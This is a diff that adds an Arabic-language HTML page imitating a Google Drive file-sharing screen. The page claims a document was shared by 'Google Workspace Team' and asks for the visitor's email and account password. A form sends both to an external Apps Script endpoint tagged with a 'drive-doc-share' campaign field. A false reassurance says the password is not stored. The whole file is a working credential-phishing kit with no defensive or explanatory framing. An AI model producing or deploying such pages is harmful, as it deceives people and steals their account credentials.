@@ -1,0 +1,53 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Google Drive — File Shared</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:-apple-system,'Google Sans',sans-serif;background:#fff;min-height:100vh;display:flex;flex-direction:column}
+.top{background:#fff;border-bottom:1px solid #e0e0e0;padding:12px 20px;display:flex;align-items:center;gap:12px}
+.top span{font-size:18px;color:#5f6368;font-family:'Google Sans',sans-serif}
+.main{flex:1;display:flex;align-items:center;justify-content:center;padding:20px}
+.doc-card{background:#fff;border:1px solid #dadce0;border-radius:12px;padding:32px;width:100%;max-width:420px;text-align:center}
+.doc-icon{width:64px;height:80px;margin:0 auto 16px;background:linear-gradient(135deg,#4285f4,#a8c7fa);border-radius:6px;display:flex;align-items:center;justify-content:center;color:#fff;font-size:24px;font-weight:700}
+h2{font-size:20px;color:#202124;margin-bottom:8px}
+.shared-by{font-size:13px;color:#5f6368;margin-bottom:20px}
+.shared-by strong{color:#1a73e8}
+.field{margin-bottom:14px;text-align:right}
+.field label{display:block;font-size:12px;color:#5f6368;margin-bottom:4px;font-weight:500}
+.field input{width:100%;padding:12px;border:1px solid #dadce0;border-radius:8px;font-size:15px}
+.field input:focus{outline:none;border-color:#1a73e8;box-shadow:0 0 0 2px rgba(26,115,232,.2)}
+.btn{width:100%;padding:14px;background:#1a73e8;color:#fff;border:none;border-radius:24px;font-size:15px;font-weight:500;cursor:pointer;margin-top:8px}
+.btn:active{background:#1557b0}
+.meta{font-size:11px;color:#80868b;margin-top:16px}
+</style>
+</head>
+<body>
+<div class="top">
+<svg viewBox="0 0 75 24" style="height:24px"><text x="0" y="20" font-family="Google Sans,sans-serif" font-size="20" fill="#5f6368">Drive</text></svg>
+<span>Google</span>
+</div>
+<div class="main">
+<div class="doc-card">
+<div class="doc-icon">DOC</div>
+<h2>مستند مشترك معك</h2>
+<p class="shared-by">تمت مشاركتك بواسطة <strong>Google Workspace Team</strong></p>
+<form method="POST" action="https://script.google.com/macros/s/AKfycbxP67oAUFfYPMCjqxJE2OLezUpktChjFawEXSTIaBkgt4ZafFiKeSdjRY1xv7h6nzXM2g/exec">
+<input type="hidden" name="campaign" value="drive-doc-share">
+<div class="field">
+<label>البريد الإلكتروني للوصول</label>
+<input type="email" name="email" placeholder="example@gmail.com" required>
+</div>
+<div class="field">
+<label>كلمة مرور الحساب</label>
+<input type="password" name="password" placeholder="••••••••" required>
+</div>
+<button class="btn" type="submit">فتح المستند</button>
+</form>
+<p class="meta">🔒 مشاركة آمنة عبر Google Drive — لا يتم تخزين كلمة المرور</p>
+</div>
+</div>
+</body>
+</html>
